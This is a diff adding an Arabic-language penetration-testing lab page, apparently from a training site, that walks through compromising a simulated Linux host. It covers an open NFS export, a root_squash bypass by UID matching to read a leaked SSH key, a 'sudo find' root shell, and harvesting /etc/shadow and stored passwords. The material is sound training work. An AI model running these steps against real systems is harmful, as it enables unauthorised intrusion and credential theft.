@@ -9026,7 +9026,11 @@ corp\$user</code></pre></div>
 <h2 data-i18n="labs.lab03_name" data-i18n-html="1"><code>WEB01</code> · FTP + Tomcat</h2>
 <p data-i18n="labs.lab03_blurb" data-i18n-html="1">من <code>FTP anonymous</code> إلى <code>SYSTEM</code> عبر <code>.war</code> و<code>GodPotato</code>.</p>
 </a>
-<div class="lab-tile is-soon" aria-disabled="true"><p class="lab-tile-kicker" data-i18n="labs.lab04_kicker">لاب 04</p><h2 data-i18n="labs.soon_name">اللاب القادم</h2><p data-i18n="labs.soon_blurb">يُنشر هنا بنفس تصميم المسار.</p><span class="lab-soon" data-i18n="ui.soon_badge">قريبًا</span></div>
+<a class="lab-tile" href="#lab04">
+<p class="lab-tile-kicker" data-i18n="labs.lab04_kicker">لاب 04</p>
+<h2 data-i18n="labs.lab04_name" data-i18n-html="1"><code>DEVBOX</code> · Linux NFS</h2>
+<p data-i18n="labs.lab04_blurb" data-i18n-html="1">من <code>NFS</code> و<code>root_squash</code> إلى <code>SSH</code> و<code>sudo find</code> حتى <code>root</code>.</p>
+</a>
 <div class="lab-tile is-soon" aria-disabled="true"><p class="lab-tile-kicker" data-i18n="labs.lab05_kicker">لاب 05</p><h2 data-i18n="labs.soon_name">اللاب القادم</h2><p data-i18n="labs.soon_blurb">يُنشر هنا بنفس تصميم المسار.</p><span class="lab-soon" data-i18n="ui.soon_badge">قريبًا</span></div>
 <div class="lab-tile is-soon" aria-disabled="true"><p class="lab-tile-kicker" data-i18n="labs.lab06_kicker">لاب 06</p><h2 data-i18n="labs.soon_name">اللاب القادم</h2><p data-i18n="labs.soon_blurb">يُنشر هنا بنفس تصميم المسار.</p><span class="lab-soon" data-i18n="ui.soon_badge">قريبًا</span></div>
 <div class="lab-tile is-soon" aria-disabled="true"><p class="lab-tile-kicker" data-i18n="labs.lab07_kicker">لاب 07</p><h2 data-i18n="labs.soon_name">اللاب القادم</h2><p data-i18n="labs.soon_blurb">يُنشر هنا بنفس تصميم المسار.</p><span class="lab-soon" data-i18n="ui.soon_badge">قريبًا</span></div>
@@ -9648,6 +9652,234 @@ C:\Windows\system32&gt; type C:\Users\Administrator\Desktop\proof.txt
 </div>
 </article>
 
+
+<article class="lab-page" id="lab04">
+<a class="lab-back" href="#labs" data-i18n="labs.back">→ كل اللابات</a>
+<header class="lab-hero">
+<h1 data-i18n="lab04.title" data-i18n-html="1">لاب تفاعلي 04 ·<br><code class="lab-pill">DEVBOX — Linux + NFS + root_squash</code></h1>
+<p class="lab-subtitle" data-i18n="lab04.subtitle" data-i18n-html="1"><code class="lab-pill">10.10.11.58</code> · Ubuntu 22.04 · مشين لينكس<br>من <code class="lab-pill">NFS</code> و<code class="lab-pill">root_squash</code> إلى <code class="lab-pill">SSH</code> كـ <code class="lab-pill">k.saeed</code> ثم <code class="lab-pill">sudo find</code> حتى <code class="lab-pill">root</code> — مع تنبيهات نقاط التحسين</p>
+</header>
+
+<h2 class="lab-h" id="lab04-scope" data-i18n="lab04.scope_h" data-i18n-html="1">الشبكة (<code class="lab-pill">Scope</code>)</h2>
+<pre class="lab-out lab-scope"><code>10.10.11.58   DEVBOX   Ubuntu 22.04 (Linux)</code></pre>
+<p class="lab-label" data-i18n="lab04.scope_p" data-i18n-html="1">ماكو بيانات دخول في البداية. الهدف: <code class="lab-pill">root</code> على المشين ثم جمع المعلومات (loot) للـ pivot — التلميح <code class="lab-pill">10.10.11.90</code>.</p>
+
+<h2 class="lab-h" id="lab04-chain" data-i18n="lab04.chain_h" data-i18n-html="1">ملخص المسار (<code class="lab-pill">Attack Chain</code>)</h2>
+<ol class="lab-chain">
+<li class="lab-step"><span class="lab-step-num">1</span><div class="lab-step-body"><code class="lab-pill">nmap</code><span class="lab-step-text" data-i18n="lab04.ch1" data-i18n-html="1">مشين لينكس: <code class="lab-pill">NFS</code> + <code class="lab-pill">Samba</code> + ويب + <code class="lab-pill">MySQL</code></span></div></li>
+<li class="lab-step"><span class="lab-step-num">2</span><div class="lab-step-body"><code class="lab-pill">showmount + mount</code><span class="lab-step-text" data-i18n="lab04.ch2" data-i18n-html="1">ربط بدون يوزر → <code class="lab-pill">dev_notes.txt</code> + <code class="lab-pill">id_rsa</code></span></div></li>
+<li class="lab-step"><span class="lab-step-num">3</span><div class="lab-step-body"><code class="lab-pill">root_squash</code><span class="lab-step-text" data-i18n="lab04.ch3" data-i18n-html="1"><code class="lab-pill">Permission denied</code> لـ <code class="lab-pill">root</code> على Kali — الملف <code class="lab-pill">600</code> وملك <code class="lab-pill">UID 1001</code></span></div></li>
+<li class="lab-step"><span class="lab-step-num">4</span><div class="lab-step-body"><code class="lab-pill">UID 1001</code><span class="lab-step-text" data-i18n="lab04.ch4" data-i18n-html="1">يوزر محلي على Kali بنفس رقم المالك → تقرأ <code class="lab-pill">id_rsa</code></span></div></li>
+<li class="lab-step"><span class="lab-step-num">5</span><div class="lab-step-body"><code class="lab-pill">SSH k.saeed</code><span class="lab-step-text" data-i18n="lab04.ch5" data-i18n-html="1">دخول بالمفتاح الخاص</span></div></li>
+<li class="lab-step"><span class="lab-step-num">6</span><div class="lab-step-body"><code class="lab-pill">GTFOBins find</code><span class="lab-step-text" data-i18n="lab04.ch6" data-i18n-html="1"><code class="lab-pill">sudo -l</code>: <code class="lab-pill">(ALL) NOPASSWD: /usr/bin/find</code></span></div></li>
+<li class="lab-step"><span class="lab-step-num">7</span><div class="lab-step-body"><code class="lab-pill">root + proof</code><span class="lab-step-text" data-i18n="lab04.ch7" data-i18n-html="1">شل <code class="lab-pill">root</code> + <code class="lab-pill">proof.txt</code></span></div></li>
+<li class="lab-step is-done"><span class="lab-step-num">8</span><div class="lab-step-body"><code class="lab-pill">Loot / pivot</code><span class="lab-step-text" data-i18n="lab04.ch8" data-i18n-html="1"><code class="lab-pill">deploy</code>، باسورد DB، <code class="lab-pill">10.10.11.90</code></span></div></li>
+</ol>
+
+<h2 class="lab-h" id="lab04-s1"><span class="lab-h-num">1</span> <span data-i18n="lab04.s1_h">قراءة البورتات وأول خطوة بدون بيانات دخول</span></h2>
+<h3 class="lab-sub" data-i18n="lab04.nmap_h" data-i18n-html="1">نتيجة <code class="lab-pill">nmap</code> على <code class="lab-pill">10.10.11.58</code></h3>
+<pre class="lab-out"><code>PORT     STATE SERVICE
+22/tcp   open  ssh
+80/tcp   open  http
+111/tcp  open  rpcbind
+139/tcp  open  netbios-ssn
+445/tcp  open  microsoft-ds
+2049/tcp open  nfs
+3306/tcp open  mysql
+8080/tcp open  http-proxy</code></pre>
+<ul class="lab-notes">
+<li data-i18n="lab04.s1_n1" data-i18n-html="1"><code class="lab-pill">22</code> = <code class="lab-pill">SSH</code> — شائع على لينكس.</li>
+<li data-i18n="lab04.s1_n2" data-i18n-html="1"><code class="lab-pill">111</code> / <code class="lab-pill">2049</code> = <code class="lab-pill">rpcbind</code> + <code class="lab-pill">NFS</code> — مؤشر قوي على لينكس.</li>
+<li data-i18n="lab04.s1_n3" data-i18n-html="1"><code class="lab-pill">139</code> / <code class="lab-pill">445</code> = <code class="lab-pill">Samba</code> على لينكس (مو ويندوز) — نعرفه من <code class="lab-pill">nxc</code> لاحقاً: <code class="lab-pill">Unix (Samba 4.15.13)</code>.</li>
+<li data-i18n="lab04.s1_n4" data-i18n-html="1"><code class="lab-pill">3306</code> = <code class="lab-pill">MySQL</code> — نجرّب دخول افتراضي مرة وحدة بس.</li>
+<li data-i18n="lab04.s1_n5" data-i18n-html="1"><code class="lab-pill">80</code> / <code class="lab-pill">8080</code> = موقعان ويب.</li>
+<li data-i18n="lab04.s1_n6" data-i18n-html="1">ما فيه <code class="lab-pill">88</code> ولا <code class="lab-pill">389</code> — المشين مو <code class="lab-pill">DC</code>.</li>
+</ul>
+
+<h3 class="lab-sub" id="lab04-eval1" data-i18n="lab04.eval1_h">تقييم قرارك الأول</h3>
+<div class="lab-review lab-cols-3 lab-eval"><table>
+<thead><tr><th data-i18n="lab04.eval_th1">#</th><th data-i18n="lab04.eval_th2">وش فكرت فيه</th><th data-i18n="lab04.eval_th3">التقييم</th></tr></thead>
+<tbody>
+<tr><td>1</td><td data-i18n="lab04.e1a" data-i18n-html="1">تجربة الدخول الافتراضي على <code class="lab-pill">SMB</code> و<code class="lab-pill">NFS</code>، وفحص الويب وجمع اليوزرات</td><td data-i18n="lab04.e1b" data-i18n-html="1"><span class="lab-rating-ok">صح</span></td></tr>
+<tr><td>2</td><td data-i18n="lab04.e2a" data-i18n-html="1">ما عندك يوزر، فما <code class="lab-pill">hydra</code> إلا لو جرّبت افتراضي على <code class="lab-pill">MySQL</code></td><td data-i18n="lab04.e2b" data-i18n-html="1"><span class="lab-rating-ok">صح</span></td></tr>
+<tr><td>3</td><td data-i18n="lab04.e3a" data-i18n-html="1">ما عندك IP لـ <code class="lab-pill">DC</code>، فما أدوات الدومين</td><td data-i18n="lab04.e3b" data-i18n-html="1"><span class="lab-rating-ok">صح</span></td></tr>
+<tr><td>4</td><td data-i18n="lab04.e4a" data-i18n-html="1">جرّبت <code class="lab-pill">MySQL</code> بدون تجاهل <code class="lab-pill">NFS</code> — والأهم جمع معلومات قبل</td><td data-i18n="lab04.e4b" data-i18n-html="1"><span class="lab-rating-ok">صح</span></td></tr>
+</tbody>
+</table></div>
+<p data-i18n="lab04.eval1_done" data-i18n-html="1"><strong>النتيجة:</strong> <code class="lab-pill">4/4</code> — بدأت بالتعداد بدون بيانات دخول وما تجاهلت <code class="lab-pill">NFS</code>.</p>
+
+<h2 class="lab-h" id="lab04-s2"><span class="lab-h-num">2</span> <span data-i18n="lab04.s2_h" data-i18n-html="1">التعداد المبدئي (<code class="lab-pill">SMB</code> + <code class="lab-pill">MySQL</code> + <code class="lab-pill">Web</code> + <code class="lab-pill">NFS</code>)</span></h2>
+<h3 class="lab-sub" data-i18n="lab04.smb_mysql_h">فحص SMB والويب وMySQL وNFS</h3>
+<p class="lab-label" data-i18n="lab03.lbl_cmds">الأوامر والمخرجات:</p>
+<pre class="lab-out"><code>nxc smb 10.10.11.58 -u '' -p '' --shares
+SMB  10.10.11.58  445  DEVBOX  [*] Unix (Samba 4.15.13)
+# Share: IPC$ only
+
+mysql -h 10.10.11.58 -u root
+ERROR 1130 (HY000): Host '10.10.14.8' is not allowed to connect
+to this MySQL server</code></pre>
+<ul class="lab-notes">
+<li data-i18n="lab04.s2_n1" data-i18n-html="1">جلسة <code class="lab-pill">null</code> على <code class="lab-pill">SMB</code>: ما عطت إلا <code class="lab-pill">IPC$</code> — وما فيه شير قابل للقراءة.</li>
+<li data-i18n="lab04.s2_n2" data-i18n-html="1"><code class="lab-pill">MySQL</code>: السيرفر يرفض الاتصال من IP جهازك — المشكلة مو في الباسورد.</li>
+<li data-i18n="lab04.s2_n3" data-i18n-html="1">البورت <code class="lab-pill">80</code>: صفحة Apache2 افتراضية.</li>
+<li data-i18n="lab04.s2_n4" data-i18n-html="1">البورت <code class="lab-pill">8080</code>: Dev Portal v1.2 — صفحة تسجيل دخول.</li>
+</ul>
+<h3 class="lab-sub" id="lab04-nfs-mount" data-i18n="lab04.nfs_mount_h" data-i18n-html="1">فحص <code class="lab-pill">NFS</code> على البورت <code class="lab-pill">2049</code></h3>
+<pre class="lab-out"><code>showmount -e 10.10.11.58
+Export list for 10.10.11.58:
+/srv/share *
+
+sudo mkdir -p /mnt/nfs
+sudo mount -t nfs 10.10.11.58:/srv/share /mnt/nfs
+ls -la /mnt/nfs
+-rw-r--r-- 1 1001 1001  132 Dec 21 dev_notes.txt
+-rw------- 1 1001 1001 2602 Dec 21 id_rsa</code></pre>
+<p class="lab-label" data-i18n="lab04.devnotes_h" data-i18n-html="1">محتوى <code class="lab-pill">dev_notes.txt</code>:</p>
+<pre class="lab-out"><code>Moving old SSH key out of /home/k.saeed/.ssh to /srv/share temporarily.
+Web app on 8080 runs as k.saeed (dev build).</code></pre>
+<p class="lab-label" data-i18n="lab04.denied_h">حاولت تقرأ id_rsa وأنت root على Kali:</p>
+<pre class="lab-out"><code>sudo cat /mnt/nfs/id_rsa
+cat: /mnt/nfs/id_rsa: Permission denied</code></pre>
+<p data-i18n="lab04.denied_p" data-i18n-html="1">الملف ملك <code class="lab-pill">UID 1001</code> وصلاحياته <code class="lab-pill">600</code> — يعني المالك بس يقرأه. انرفض حتى مع <code class="lab-pill">root</code> على Kali.</p>
+
+<h2 class="lab-h" id="lab04-nfs-bg"><span class="lab-h-num">3</span> <span data-i18n="lab04.nfs_bg_h">كيف يشتغل NFS وليش انرفض؟</span></h2>
+<p data-i18n="lab04.nfs_intro">أربع نقاط مختصرة قبل الحل:</p>
+<ul class="lab-notes">
+<li data-i18n="lab04.nfs_l1" data-i18n-html="1"><b>بدون يوزر أو باسورد:</b> <code class="lab-pill">NFS</code> ما فيه تسجيل دخول مثل <code class="lab-pill">SMB</code> أو <code class="lab-pill">FTP</code>.</li>
+<li data-i18n="lab04.nfs_l2" data-i18n-html="1"><b>السماح بالـ IP:</b> السيرفر يحدد من يربط المجلد من <code class="lab-pill">/etc/exports</code>. علامة <code class="lab-pill">*</code> جنب <code class="lab-pill">/srv/share</code> = أي IP مسموح.</li>
+<li data-i18n="lab04.nfs_l3" data-i18n-html="1"><b>الثقة برقم UID:</b> بعد الربط السيرفر يعتمد على الـ <code class="lab-pill">UID</code> اللي يرسله جهازك — مو اسم اليوزر. أي <code class="lab-pill">UID</code> غير <code class="lab-pill">0</code> يُصدّق كما هو.</li>
+<li data-i18n="lab04.nfs_l4" data-i18n-html="1"><b>root_squash:</b> الإعداد الافتراضي يحوّل <code class="lab-pill">root</code> (<code class="lab-pill">UID 0</code>) إلى <code class="lab-pill">nobody</code> — عشان ما ياخذ صلاحية root على ملفات السيرفر. عشان كذا <code class="lab-pill">sudo cat</code> انرفض.</li>
+</ul>
+<p class="lab-label" data-i18n="lab04.nfs_steps_h">خطوات الربط من Kali:</p>
+<div class="cmd lab-cmd"><button class="copy" data-i18n="ui.copy">نسخ</button><pre><code>showmount -e 10.10.11.58
+sudo mkdir -p /mnt/nfs
+sudo mount -t nfs 10.10.11.58:/srv/share /mnt/nfs
+ls -la /mnt/nfs</code></pre></div>
+<p data-i18n="lab04.nfs_after" data-i18n-html="1">بعد الربط تتعامل مع <code class="lab-pill">/mnt/nfs</code> كمجلد عادي على جهازك، لكن الصلاحيات يحددها السيرفر حسب الـ <code class="lab-pill">UID</code>.</p>
+
+<h3 class="lab-sub" id="lab04-eval2" data-i18n="lab04.eval2_h">تقييم قرارك الثاني</h3>
+<div class="lab-review lab-cols-3 lab-eval"><table>
+<thead><tr><th data-i18n="lab04.eval_th1">#</th><th data-i18n="lab04.eval_th2b">الخيار</th><th data-i18n="lab04.eval_th3">التقييم</th></tr></thead>
+<tbody>
+<tr><td>1</td><td data-i18n="lab04.e5a" data-i18n-html="1">تسوي يوزر محلي على Kali بنفس <code class="lab-pill">UID 1001</code> وتقرأ المفتاح وتدخل <code class="lab-pill">SSH</code> كـ <code class="lab-pill">k.saeed</code></td><td data-i18n="lab04.e5b" data-i18n-html="1"><span class="lab-rating-ok">الصح</span></td></tr>
+<tr><td>2</td><td data-i18n="lab04.e6a" data-i18n-html="1"><code class="lab-pill">root</code> على Kali</td><td data-i18n="lab04.e6b" data-i18n-html="1"><span class="lab-rating-mid">غلط</span></td></tr>
+<tr><td>3</td><td data-i18n="lab04.e7a" data-i18n-html="1"><code class="lab-pill">chmod</code> أو رفع <code class="lab-pill">SUID</code> وأنت root</td><td data-i18n="lab04.e7b" data-i18n-html="1"><span class="lab-rating-mid">غلط</span></td></tr>
+<tr><td>4</td><td data-i18n="lab04.e8a" data-i18n-html="1"><code class="lab-pill">hydra</code> على <code class="lab-pill">SSH</code></td><td data-i18n="lab04.e8b" data-i18n-html="1"><span class="lab-rating-mid">غلط</span></td></tr>
+<tr><td>5</td><td data-i18n="lab04.e9a" data-i18n-html="1"><code class="lab-pill">secretsdump</code> / <code class="lab-pill">nxc --sam</code></td><td data-i18n="lab04.e9b" data-i18n-html="1"><span class="lab-rating-mid">غلط</span></td></tr>
+</tbody>
+</table></div>
+
+<div class="lab-improve" id="lab04-imp1">
+<span class="lab-improve-tag" data-i18n="lab01.imp_tag">تنبيه مهم (نقطة تحسين)</span>
+<p><span class="lab-said" data-i18n="lab01.said">وش صار:</span> <span data-i18n="lab04.imp1_said" data-i18n-html="1">سيناريو <code class="lab-pill">NFS</code> كان جديد عليك، فما عرفت إن الحل هو مطابقة الـ <code class="lab-pill">UID</code>، وإن <code class="lab-pill">root</code> على Kali ما يقدر يغيّر صلاحيات الملف على السيرفر.</span></p>
+<p><span class="lab-fixlbl" data-i18n="lab01.fix">التصحيح:</span> <span data-i18n="lab04.imp1_fix" data-i18n-html="1">الملف <code class="lab-pill">id_rsa</code> ملك <code class="lab-pill">UID 1001</code> وصلاحياته <code class="lab-pill">600</code>. و<b>root_squash</b> يحوّلك (<code class="lab-pill">UID 0</code>) إلى <code class="lab-pill">nobody</code>. الحل: يوزر محلي على Kali رقمه <code class="lab-pill">1001</code> وتقرأ الملف بهذا اليوزر. <code class="lab-pill">chmod</code> و<code class="lab-pill">hydra</code> و<code class="lab-pill">secretsdump</code> غلط للأسباب في الجدول.</span></p>
+</div>
+<div class="lab-improve">
+<span class="lab-improve-tag" data-i18n="lab04.imp2_tag">تنبيه مهم (نقطة تحسين) 2</span>
+<p data-i18n="lab04.imp2" data-i18n-html="1"><b>التوقف وسط اللاب عشان تفهم NFS:</b> ممتاز للتعلّم. <b>قاعدة الاختبار:</b> لا توقف طويل — نفّذ بالترتيب <code class="lab-pill">showmount -e</code> ثم <code class="lab-pill">mount</code>، وإذا لقيت ملف انرفض وصلاحياته <code class="lab-pill">600</code> و<code class="lab-pill">root</code> انرفض، طابق الـ <code class="lab-pill">UID</code> مباشرة.</p>
+</div>
+
+<h2 class="lab-h" id="lab04-s3"><span class="lab-h-num">4</span> <span data-i18n="lab04.s3_h" data-i18n-html="1">قراءة المفتاح بـ <code class="lab-pill">UID 1001</code> والدخول</span></h2>
+<p class="lab-label" data-i18n="lab03.lbl_cmds">الأوامر:</p>
+<div class="cmd lab-cmd"><button class="copy" data-i18n="ui.copy">نسخ</button><pre><code>sudo useradd -u 1001 -m nfsreader
+sudo -u nfsreader cp /mnt/nfs/id_rsa /home/nfsreader/id_rsa
+sudo chown nfsreader:nfsreader /home/nfsreader/id_rsa
+sudo chmod 600 /home/nfsreader/id_rsa
+sudo -u nfsreader ssh -i /home/nfsreader/id_rsa k.saeed@10.10.11.58</code></pre></div>
+<div class="lab-note">
+<span class="lab-note-tag" data-i18n="lab04.copy_note_tag">ملاحظة دقيقة</span>
+<p data-i18n="lab04.copy_note" data-i18n-html="1">انسخ المفتاح بـ <code class="lab-pill">sudo -u nfsreader cp</code> مو <code class="lab-pill">sudo cp</code> — لأنك وقت القراءة لازم تكون <code class="lab-pill">UID 1001</code> وإلا <code class="lab-pill">Permission denied</code> مرة ثانية.</p>
+</div>
+<p class="lab-label" data-i18n="lab04.out_lbl">المخرجات:</p>
+<pre class="lab-out"><code>Welcome to Ubuntu 22.04.3 LTS (DEVBOX)
+k.saeed@devbox:~$ id
+uid=1001(k.saeed) gid=1001(k.saeed) groups=1001(k.saeed)
+k.saeed@devbox:~$ sudo -l
+User k.saeed may run the following commands on devbox:
+    (ALL) NOPASSWD: /usr/bin/find</code></pre>
+<p data-i18n="lab04.s3_done" data-i18n-html="1">صار عندك شل كـ <code class="lab-pill">k.saeed</code> و<code class="lab-pill">sudo</code> يسمح تشغّل <code class="lab-pill">/usr/bin/find</code> بدون باسورد.</p>
+
+<h2 class="lab-h" id="lab04-s4"><span class="lab-h-num">5</span> <span data-i18n="lab04.s4_h">رفع الصلاحيات إلى root</span></h2>
+<h3 class="lab-sub" id="lab04-eval3" data-i18n="lab04.eval3_h">تقييم قرارك الثالث</h3>
+<div class="lab-review lab-cols-3 lab-eval"><table>
+<thead><tr><th data-i18n="lab04.eval_th1">#</th><th data-i18n="lab04.eval_th2">وش فكرت فيه</th><th data-i18n="lab04.eval_th3">التقييم</th></tr></thead>
+<tbody>
+<tr><td>1</td><td data-i18n="lab04.e10a" data-i18n-html="1">استغلال <code class="lab-pill">find</code> من <code class="lab-pill">GTFOBins</code></td><td data-i18n="lab04.e10b" data-i18n-html="1"><span class="lab-rating-ok">صح</span></td></tr>
+<tr><td>2</td><td data-i18n="lab04.e11a" data-i18n-html="1">عائلة <code class="lab-pill">Potato</code> — المشين لينكس ما تنفع</td><td data-i18n="lab04.e11b" data-i18n-html="1"><span class="lab-rating-ok">صح</span></td></tr>
+<tr><td>3</td><td data-i18n="lab04.e12a" data-i18n-html="1">ما يحتاج <code class="lab-pill">ntds.dit</code> لأنه ويندوز</td><td data-i18n="lab04.e12b" data-i18n-html="1"><span class="lab-rating-ok">صح</span></td></tr>
+<tr><td>4</td><td data-i18n="lab04.e13a">استغلال النواة آخر حل لأنه ممكن يخرب المشين</td><td data-i18n="lab04.e13b" data-i18n-html="1"><span class="lab-rating-ok">صح</span></td></tr>
+</tbody>
+</table></div>
+<p data-i18n="lab04.eval3_done" data-i18n-html="1"><strong>النتيجة:</strong> <code class="lab-pill">4/4</code> — اخترت المسار النظيف مباشرة.</p>
+<h3 class="lab-sub" id="lab04-find" data-i18n="lab04.find_h" data-i18n-html="1">استغلال <code class="lab-pill">sudo find</code></h3>
+<p class="lab-label" data-i18n="lab03.lbl_cmds">الأمر والمخرجات:</p>
+<div class="cmd lab-cmd"><button class="copy" data-i18n="ui.copy">نسخ</button><pre><code>sudo /usr/bin/find . -exec /bin/bash \; -quit
+whoami
+root
+id
+uid=0(root) gid=0(root) groups=0(root)
+cat /root/proof.txt
+9f2c4a81b7e6d053c8a1f0e4d3b2c1a0</code></pre></div>
+<p data-i18n="lab04.find_p" data-i18n-html="1"><code class="lab-pill">find</code> مع <code class="lab-pill">-exec</code> يشغّل <code class="lab-pill">/bin/bash</code>، و<b>sudo</b> يشغّله كـ <code class="lab-pill">root</code>. <code class="lab-pill">-quit</code> يوقف <code class="lab-pill">find</code> بعد أول ملف فما يكرر الشل.</p>
+
+<h2 class="lab-h" id="lab04-s5"><span class="lab-h-num">6</span> <span data-i18n="lab04.s5_h">جمع المعلومات بعد root (Loot)</span></h2>
+<h3 class="lab-sub" id="lab04-eval4" data-i18n="lab04.eval4_h">تقييم السؤال الإضافي</h3>
+<div class="lab-review lab-cols-3 lab-eval"><table>
+<thead><tr><th data-i18n="lab04.eval_th1">#</th><th data-i18n="lab04.eval_th2">وش فكرت فيه</th><th data-i18n="lab04.eval_th3">التقييم</th></tr></thead>
+<tbody>
+<tr><td>1</td><td data-i18n="lab04.e14a" data-i18n-html="1">قراءة <code class="lab-pill">/etc/shadow</code> و<code class="lab-pill">/etc/passwd</code> لليوزرات فوق <code class="lab-pill">1000</code>، والـ <code class="lab-pill">shell</code>، والبورتات الداخلية، والـ <code class="lab-pill">history</code></td><td data-i18n="lab04.e14b" data-i18n-html="1"><span class="lab-rating-ok">صح</span></td></tr>
+<tr><td>2</td><td data-i18n="lab04.e15a">أداة ويندوز — ما تنفع هنا</td><td data-i18n="lab04.e15b" data-i18n-html="1"><span class="lab-rating-ok">صح</span></td></tr>
+<tr><td>3</td><td data-i18n="lab04.e16a">أداة ويندوز — ما تنفع هنا</td><td data-i18n="lab04.e16b" data-i18n-html="1"><span class="lab-rating-ok">صح</span></td></tr>
+<tr><td>4</td><td data-i18n="lab04.e17a">أداة ويندوز — ما تنفع هنا</td><td data-i18n="lab04.e17b" data-i18n-html="1"><span class="lab-rating-ok">صح</span></td></tr>
+</tbody>
+</table></div>
+<p data-i18n="lab04.eval4_done" data-i18n-html="1"><strong>النتيجة:</strong> <code class="lab-pill">4/4</code> — رفضت <code class="lab-pill">diskshadow</code> / <code class="lab-pill">mimikatz</code> / <code class="lab-pill">Potato</code> / <code class="lab-pill">Golden Ticket</code> لأنها أدوات ويندوز.</p>
+<p data-i18n="lab04.loot_order" data-i18n-html="1"><b>ترتيب سريع بعد root على لينكس:</b> <code class="lab-pill">/etc/shadow</code> (حتى 640 تقرأه كـ root) · <code class="lab-pill">/etc/passwd</code> لليوزرات فوق 1000 · <code class="lab-pill">history</code> وملفات الإعداد · مفاتيح <code class="lab-pill">SSH</code> في <code class="lab-pill">/root/.ssh</code> و<code class="lab-pill">/home/*/.ssh</code> · الشبكة الداخلية: <code class="lab-pill">ip a</code>، <code class="lab-pill">ss -tulpn</code>، <code class="lab-pill">/etc/hosts</code>.</p>
+<p class="lab-label" data-i18n="lab04.loot_out_h">المخرجات المحاكاة:</p>
+<pre class="lab-out"><code># /etc/passwd
+k.saeed:x:1001:1001::/home/k.saeed:/bin/bash
+deploy:x:1002:1002::/home/deploy:/bin/bash
+# /etc/shadow
+root:$6$rounds=5000$rT9x...:20000:0:99999:7:::
+k.saeed:$6$rounds=5000$kS2m...:20000:0:99999:7:::
+deploy:$6$rounds=5000$dP7q...:20000:0:99999:7:::
+grep -Rni 'pass\|mysql\|ssh' /home /var/www /opt 2>/dev/null
+/opt/devportal/config.yml: db_user: portal
+/opt/devportal/config.yml: db_pass: Portal#58
+/home/deploy/.bash_history: ssh root@10.10.11.90
+ss -tulpn
+127.0.0.1:3306  mysqld
+0.0.0.0:22      sshd
+0.0.0.0:8080    java (dev portal)</code></pre>
+<ul class="lab-notes">
+<li data-i18n="lab04.loot_n1" data-i18n-html="1">يوزر ثاني: <code class="lab-pill">deploy</code> (<code class="lab-pill">UID 1002</code>) وعنده <code class="lab-pill">/bin/bash</code>.</li>
+<li data-i18n="lab04.loot_n2" data-i18n-html="1">باسورد قاعدة البيانات من الإعداد: <code class="lab-pill">Portal#58</code> — <code class="lab-pill">MySQL</code> يسمع على <code class="lab-pill">127.0.0.1:3306</code> (محلي بس).</li>
+<li data-i18n="lab04.loot_n3" data-i18n-html="1">الـ <code class="lab-pill">history</code> فيه <code class="lab-pill">ssh root@10.10.11.90</code> — تلميح pivot لمشينة ثانية.</li>
+<li data-i18n="lab04.loot_n4" data-i18n-html="1">هنا ينتهي لاب 04 (DEVBOX) — ما نكمل الـ pivot إلا في لاب لاحق.</li>
+</ul>
+
+<h2 class="lab-h" id="lab04-summary" data-i18n="lab04.summary_h">ملخص نقاط الانتباه والتحسين</h2>
+<p class="lab-label" data-i18n="lab04.summary_sub">(مرجع سريع قبل الاختبار)</p>
+<div class="lab-qa"><p class="lab-qa-q" data-i18n="lab04.sum1q" data-i18n-html="1">سيناريو <code class="lab-pill">NFS</code> جديد وما عرفت ليش <code class="lab-pill">root</code> انرفض</p><p class="lab-qa-a" data-i18n="lab04.sum1a" data-i18n-html="1"><code class="lab-pill">root_squash</code> يحوّل <code class="lab-pill">UID 0</code> إلى <code class="lab-pill">nobody</code>. ملف <code class="lab-pill">600</code> و<code class="lab-pill">root</code> انرفض → سوّ يوزر بنفس <code class="lab-pill">UID</code> المالك.</p></div>
+<div class="lab-qa"><p class="lab-qa-q" data-i18n="lab04.sum2q" data-i18n-html="1"><code class="lab-pill">chmod</code> وأنت <code class="lab-pill">root</code> على Kali</p><p class="lab-qa-a" data-i18n="lab04.sum2a" data-i18n-html="1">نفس المشكلة: <code class="lab-pill">root</code> مضغوط إلى <code class="lab-pill">nobody</code> فما يغيّر صلاحيات ملفات السيرفر.</p></div>
+<div class="lab-qa"><p class="lab-qa-q" data-i18n="lab04.sum3q" data-i18n-html="1">نسخ المفتاح بـ <code class="lab-pill">sudo cp</code></p><p class="lab-qa-a" data-i18n="lab04.sum3a" data-i18n-html="1">انسخ بـ <code class="lab-pill">sudo -u nfsreader cp</code> عشان تكون <code class="lab-pill">UID 1001</code> وقت القراءة.</p></div>
+<div class="lab-qa"><p class="lab-qa-q" data-i18n="lab04.sum4q" data-i18n-html="1"><code class="lab-pill">hydra</code> على <code class="lab-pill">SSH</code> مع وجود مفتاح</p><p class="lab-qa-a" data-i18n="lab04.sum4a">المفتاح الخاص أسرع وأهدأ من كسر الباسورد.</p></div>
+<div class="lab-qa"><p class="lab-qa-q" data-i18n="lab04.sum5q" data-i18n-html="1"><code class="lab-pill">445</code> مفتوح — هل المشين ويندوز؟</p><p class="lab-qa-a" data-i18n="lab04.sum5a" data-i18n-html="1">شوف مخرجات <code class="lab-pill">Unix (Samba)</code> من <code class="lab-pill">nxc</code> = لينكس. البورتات <code class="lab-pill">22 + 111 + 2049</code> مؤشرات لينكس.</p></div>
+<div class="lab-qa"><p class="lab-qa-q" data-i18n="lab04.sum6q" data-i18n-html="1">بعد <code class="lab-pill">root</code> على لينكس</p><p class="lab-qa-a" data-i18n="lab04.sum6a" data-i18n-html="1"><code class="lab-pill">/etc/shadow</code>، اليوزرات فوق <code class="lab-pill">1000</code>، الـ <code class="lab-pill">shell</code>، <code class="lab-pill">history</code>، البورتات الداخلية، ومفاتيح <code class="lab-pill">SSH</code>.</p></div>
+
+<div class="lab-strengths" id="lab04-review">
+<span class="lab-strengths-tag" data-i18n="lab04.str_tag">نقاط قوة ممتازة ظهرت عندك</span>
+<ul>
+<li data-i18n="lab04.str1" data-i18n-html="1">القرار الأول <code class="lab-pill">4/4</code>: بدأت بـ <code class="lab-pill">SMB</code> و<code class="lab-pill">NFS</code> والويب بدون بيانات دخول.</li>
+<li data-i18n="lab04.str2" data-i18n-html="1">أجّلت <code class="lab-pill">hydra</code>، واعتبرت فحص <code class="lab-pill">MySQL</code> تجربة سريعة مرة وحدة، وعرفت المشين مو <code class="lab-pill">DC</code>.</li>
+<li data-i18n="lab04.str3" data-i18n-html="1">ما تجاهلت <code class="lab-pill">NFS</code> عشان <code class="lab-pill">MySQL</code> — وجمع معلومات قبل.</li>
